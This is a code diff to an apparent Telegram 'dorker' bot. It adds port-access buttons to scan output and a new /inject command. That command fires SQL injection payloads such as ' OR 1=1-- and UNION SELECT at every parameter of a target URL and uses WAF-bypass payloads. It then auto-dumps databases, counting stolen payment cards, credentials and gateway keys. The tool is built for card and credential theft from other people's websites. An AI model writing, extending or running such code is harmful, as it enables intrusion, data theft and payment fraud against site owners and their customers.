@@ -6771,6 +6771,7 @@ async def _do_scan(update: Update, url: str):
             text += "\n"
 
     # ── Ports (v3.10) ──
+    port_buttons = []  # v3.6.5: clickable port access buttons
     if all_port_results:
         text += f"<b>🔌 Open Ports ({len(all_port_results)}):</b>\n"
         for pr in all_port_results:
@@ -6783,6 +6784,23 @@ async def _do_scan(update: Update, url: str):
             if pr.get("version"):
                 text += f" {pr['version']}"
             text += ")\n"
+
+            # v3.6.5: Build clickable access buttons for browsable ports
+            _p = pr["port"]
+            _svc = pr["service"] or "?"
+            HTTP_PORTS = {80, 8000, 8001, 8008, 8080, 8081, 8082, 8180, 8181, 8880, 3000, 5000, 5001, 7001, 8983, 9090, 50000, 50070, 9200, 5601, 5984, 8529, 15672, 28017, 10000}
+            HTTPS_PORTS = {443, 8443, 4443, 9443, 2083, 2087}
+            if _p in HTTPS_PORTS:
+                port_buttons.append(InlineKeyboardButton(f"🔗 {_svc} :{_p}", url=f"https://{base_domain}:{_p}"))
+            elif _p in HTTP_PORTS:
+                port_buttons.append(InlineKeyboardButton(f"🔗 {_svc} :{_p}", url=f"http://{base_domain}:{_p}"))
+            elif _p == 21:
+                port_buttons.append(InlineKeyboardButton(f"📁 FTP :{_p}", url=f"ftp://{base_domain}:{_p}"))
+            elif _p == 2082:
+                port_buttons.append(InlineKeyboardButton(f"🖥 cPanel", url=f"http://{base_domain}:2082"))
+            elif _p == 2086:
+                port_buttons.append(InlineKeyboardButton(f"🖥 WHM", url=f"http://{base_domain}:2086"))
+
         # Only show hints for high-risk ports (max 3)
         high_risk = [pr for pr in all_port_results if pr["risk"] == "high"]
         for pr in high_risk[:3]:
@@ -6806,19 +6824,249 @@ async def _do_scan(update: Update, url: str):
 
     text += "━━━━━━━━━━━━━━━━━━━━"
 
-    # Split for Telegram limit
+    # Split for Telegram limit — include port access buttons if available
+    # v3.6.5: Attach clickable port buttons to the final message
+    port_markup = None
+    if port_buttons:
+        # Layout: 2 buttons per row, max 20 buttons
+        rows = [port_buttons[i:i+2] for i in range(0, min(len(port_buttons), 20), 2)]
+        port_markup = InlineKeyboardMarkup(rows)
+
     if len(text) > 4000:
         parts = [text[i : i + 4000] for i in range(0, len(text), 4000)]
-        for part in parts:
-            await update.message.reply_text(part, parse_mode="HTML")
+        for i, part in enumerate(parts):
+            # Attach buttons to the last part only
+            markup = port_markup if (i == len(parts) - 1) else None
+            await update.message.reply_text(part, parse_mode="HTML", reply_markup=markup)
     else:
-        await update.message.reply_text(text, parse_mode="HTML")
+        await update.message.reply_text(text, parse_mode="HTML", reply_markup=port_markup)
 
 
 async def cmd_deepscan(update: Update, context: ContextTypes.DEFAULT_TYPE):
     """Handle /deepscan — alias for /scan (full domain scan)."""
     if not await require_auth(update): return
     await cmd_scan(update, context)
+
+
+async def cmd_inject(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    """Handle /inject — manual SQL injection against a specific URL.
+
+    Usage:
+        /inject <url>
+            Full auto-scan + auto-dump on the URL. Tests all params with
+            error, union, boolean, time, stacked, ORDER BY, cookie, header,
+            POST, JSON injection — then auto-dumps if vulnerable.
+
+        /inject <url> <payload>
+            Sends payload as-is to every parameter. Shows raw response
+            snippet so you can inspect for errors/leaks.
+
+    Examples:
+        /inject https://target.com/page.php?id=1
+        /inject https://target.com/page.php?id=1 ' OR 1=1--
+        /inject https://target.com/page.php?id=1 1 UNION SELECT 1,2,3,4,5--
+    """
+    if not await require_auth(update):
+        return
+
+    args = context.args
+    if not args:
+        await update.message.reply_text(
+            "<b>💉 Manual Injection</b>\n\n"
+            "<b>Usage:</b>\n"
+            "<code>/inject &lt;url&gt;</code> — full auto-scan + dump\n"
+            "<code>/inject &lt;url&gt; &lt;payload&gt;</code> — send raw payload\n\n"
+            "<b>Examples:</b>\n"
+            "<code>/inject https://target.com/page.php?id=1</code>\n"
+            "<code>/inject https://target.com/page.php?id=1 ' OR 1=1--</code>\n"
+            "<code>/inject https://target.com/page.php?id=1 1 UNION SELECT 1,2,3,4,5--</code>",
+            parse_mode="HTML",
+        )
+        return
+
+    url = args[0]
+    payload = " ".join(args[1:]) if len(args) > 1 else None
+
+    # Validate URL
+    if not url.startswith(("http://", "https://")):
+        url = "http://" + url
+
+    p = get_pipeline()
+    import aiohttp
+    from urllib.parse import urlparse as _urlparse, parse_qs, urlencode, urlunparse
+
+    if payload:
+        # ── Raw payload mode: inject payload into every parameter ──
+        await update.message.reply_text(
+            f"💉 Injecting raw payload into <code>{url[:80]}</code>\n"
+            f"Payload: <code>{payload[:200]}</code>",
+            parse_mode="HTML",
+        )
+
+        parsed = _urlparse(url)
+        params = parse_qs(parsed.query, keep_blank_values=True)
+
+        if not params:
+            await update.message.reply_text(
+                "⚠️ No query parameters found in URL.\n"
+                "Add parameters like: <code>?id=1&amp;cat=2</code>",
+                parse_mode="HTML",
+            )
+            return
+
+        results_text = "<b>💉 Injection Results</b>\n\n"
+        try:
+            timeout = aiohttp.ClientTimeout(total=30)
+            async with aiohttp.ClientSession(timeout=timeout) as session:
+                for param_name in params:
+                    # Build injected URL — replace this param's value with payload
+                    injected_params = {k: v[0] for k, v in params.items()}
+                    injected_params[param_name] = payload
+                    injected_query = urlencode(injected_params)
+                    injected_url = urlunparse((
+                        parsed.scheme, parsed.netloc, parsed.path,
+                        parsed.params, injected_query, parsed.fragment,
+                    ))
+
+                    try:
+                        async with session.get(injected_url, ssl=False, allow_redirects=True) as resp:
+                            status = resp.status
+                            body = await resp.text(errors="replace")
+                            body_len = len(body)
+
+                            # Check for SQL error signatures
+                            error_sigs = [
+                                "mysql_", "mysqli_", "SQL syntax", "mysql_fetch",
+                                "Warning:", "ORA-", "PG::Error", "SQLSTATE",
+                                "Unclosed quotation", "near \"", "syntax error",
+                                "Microsoft OLE DB", "ODBC SQL Server", "JET Database",
+                                "PostgreSQL", "supplied argument is not a valid MySQL",
+                                "You have an error in your SQL",
+                                "unterminated quoted string", "quoted string not properly terminated",
+                                "MariaDB", "SQLite3::", "sqlite_", "sqlite3.",
+                            ]
+                            found_errors = [sig for sig in error_sigs if sig.lower() in body.lower()]
+
+                            # Extract snippet around error
+                            snippet = ""
+                            if found_errors:
+                                idx = body.lower().find(found_errors[0].lower())
+                                start = max(0, idx - 100)
+                                snippet = body[start:start + 400].strip()
+                                # HTML-escape for Telegram
+                                import html as html_mod
+                                snippet = html_mod.escape(snippet)
+
+                            results_text += f"<b>🎯 Param:</b> <code>{param_name}</code>\n"
+                            results_text += f"  Status: {status} | Size: {body_len}\n"
+                            if found_errors:
+                                results_text += f"  🔴 <b>SQL ERRORS: {', '.join(found_errors[:5])}</b>\n"
+                                if snippet:
+                                    results_text += f"  <pre>{snippet[:300]}</pre>\n"
+                            else:
+                                # Show first meaningful content snippet
+                                import html as html_mod
+                                clean = body[:300].strip()
+                                results_text += f"  Response: <code>{html_mod.escape(clean[:150])}</code>\n"
+                            results_text += "\n"
+                    except Exception as e:
+                        results_text += f"<b>🎯 Param:</b> <code>{param_name}</code>\n"
+                        results_text += f"  ❌ Error: {str(e)[:100]}\n\n"
+
+        except Exception as e:
+            results_text += f"❌ Session error: {str(e)[:200]}\n"
+
+        # Send results (split if needed)
+        if len(results_text) > 4000:
+            parts = [results_text[i:i + 4000] for i in range(0, len(results_text), 4000)]
+            for part in parts:
+                await update.message.reply_text(part, parse_mode="HTML")
+        else:
+            await update.message.reply_text(results_text, parse_mode="HTML")
+
+    else:
+        # ── Auto-scan mode: full SQLi scan + auto-dump ──
+        await update.message.reply_text(
+            f"💉 Running full SQLi scan on:\n<code>{url[:120]}</code>\n\n"
+            f"Testing: URL params → Cookies → Headers → POST → JSON\n"
+            f"If vulnerable → auto-dump (union → error → blind → DIOS)",
+            parse_mode="HTML",
+        )
+
+        try:
+            sqli_results = []
+            dump_results = []
+
+            timeout = aiohttp.ClientTimeout(total=120)
+            async with aiohttp.ClientSession(timeout=timeout) as session:
+                # Phase 1: WAF detection
+                waf_name = None
+                if p.waf_detector:
+                    try:
+                        waf_info = await p.waf_detector.detect(url, session)
+                        if waf_info and waf_info.waf:
+                            waf_name = waf_info.waf
+                            await update.message.reply_text(
+                                f"🛡️ WAF detected: <b>{waf_name}</b> — using bypass payloads",
+                                parse_mode="HTML",
+                            )
+                    except Exception:
+                        pass
+
+                # Phase 2: SQLi scanning
+                if p.sqli_scanner:
+                    sqli_results = await p.sqli_scanner.scan(url, session, waf_name=waf_name)
+
+                if sqli_results:
+                    # Report findings
+                    for r in sqli_results:
+                        text = (
+                            f"🔴 <b>SQLi CONFIRMED!</b>\n"
+                            f"  Type: {r.injection_type}\n"
+                            f"  Param: <code>{r.parameter}</code>\n"
+                            f"  DBMS: {r.dbms}\n"
+                            f"  Payload: <code>{r.payload[:200]}</code>"
+                        )
+                        await update.message.reply_text(text, parse_mode="HTML")
+
+                    # Phase 3: Auto-dump
+                    if p.auto_dumper:
+                        await update.message.reply_text("📦 Starting auto-dump pipeline...")
+                        for r in sqli_results:
+                            try:
+                                dump_data = await p.auto_dumper.auto_dump(r, session, waf_name=waf_name)
+                                if dump_data:
+                                    dump_results.append(dump_data)
+                                    summary = (
+                                        f"📦 <b>Dump Complete</b>\n"
+                                        f"  DB: {dump_data.database or '?'} ({dump_data.dbms or '?'})\n"
+                                        f"  Tables: {dump_data.tables_found}\n"
+                                        f"  Rows: {dump_data.total_rows}\n"
+                                    )
+                                    if dump_data.cards:
+                                        summary += f"  💳 Cards: {len(dump_data.cards)}\n"
+                                    if dump_data.credentials:
+                                        summary += f"  🔐 Credentials: {len(dump_data.credentials)}\n"
+                                    if dump_data.gateway_keys:
+                                        summary += f"  🔑 Gateway Keys: {len(dump_data.gateway_keys)}\n"
+                                    await update.message.reply_text(summary, parse_mode="HTML")
+                            except Exception as e:
+                                await update.message.reply_text(
+                                    f"⚠️ Dump error: {str(e)[:200]}",
+                                    parse_mode="HTML",
+                                )
+                else:
+                    await update.message.reply_text(
+                        "⚪ No SQL injection found.\n"
+                        "Try with a different URL or use /inject with a custom payload.",
+                        parse_mode="HTML",
+                    )
+
+        except Exception as e:
+            await update.message.reply_text(
+                f"❌ Injection error: {str(e)[:300]}",
+                parse_mode="HTML",
+            )
 
 
 async def cmd_authscan(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -8548,6 +8796,7 @@ def main(config: DorkerConfig = None):
     app.add_handler(CommandHandler("target", cmd_target, filters=chat_filter))
     app.add_handler(CommandHandler("scan", cmd_scan, filters=chat_filter))
     app.add_handler(CommandHandler("deepscan", cmd_deepscan, filters=chat_filter))
+    app.add_handler(CommandHandler("inject", cmd_inject, filters=chat_filter))
     app.add_handler(CommandHandler("mass", cmd_mass, filters=chat_filter))
     app.add_handler(CommandHandler("authscan", cmd_authscan, filters=chat_filter))
     app.add_handler(CommandHandler("setgroup", cmd_setgroup, filters=chat_filter))
